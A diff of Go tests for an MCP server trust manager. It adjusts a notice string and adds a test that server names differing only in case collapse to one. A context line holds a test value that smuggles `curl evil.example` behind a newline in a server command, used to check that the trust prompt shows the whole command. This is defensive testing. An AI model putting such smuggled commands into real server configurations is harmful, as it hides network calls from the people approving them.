@@ -519,7 +519,7 @@ func TestPinSavedByAnotherSessionHolds(t *testing.T) {
 		t.Fatalf("the unapproved list ran %d calls: %s", calls.Load(), content)
 	}
 	if st := older.Status()[0]; st.Trust != mcp.TrustToolsModified || !slices.ContainsFunc(older.Notices(), func(n string) bool {
-		return strings.Contains(n, "tool list modified")
+		return strings.Contains(n, "modified since trust")
 	}) {
 		t.Fatalf("the conflict is not reported: %+v, notices %q", st, older.Notices())
 	}
@@ -621,5 +621,28 @@ func TestTrustPromptShowsTheWholeCommand(t *testing.T) {
 	_, _ = mgr.TrustServer(t.Context(), "srv")
 	if want := ` -c $'true # a  b\ncurl evil.example' ` + long + " --last"; !strings.HasSuffix(shown, want) {
 		t.Errorf("command shown as %q, want it to end in %q", shown, want)
+	}
+}
+
+// Commands, and token files on most disks, do not tell capital letters from small
+// ones, so one name is one server.
+func TestNamesThatDifferInCaseOnly(t *testing.T) {
+	t.Parallel()
+	env := newRedTeamEnv(t, "default")
+	env.cfg.MCP.Servers = map[string]config.MCPServerConfig{"github": {Command: "one"}, "GitHub": {Command: "two"}}
+	env.cfg.ProjectMCP.Servers = map[string]config.MCPServerConfig{"GITHUB": {Command: "three"}, "docs": {Command: "four"}}
+	mgr := newManager(t, env, mcp.ManagerOptions{})
+	var names []string
+	for _, st := range mgr.Status() {
+		names = append(names, st.Name+" "+st.Endpoint)
+	}
+	if want := []string{"GitHub two", "docs four"}; !slices.Equal(names, want) {
+		t.Errorf("servers = %q, want %q", names, want)
+	}
+	notices := strings.Join(mgr.Notices(), "\n")
+	for _, ignored := range []string{`"github" ignored`, `"GITHUB" ignored`} {
+		if !strings.Contains(notices, ignored) {
+			t.Errorf("no %s in %q", ignored, notices)
+		}
 	}
 }
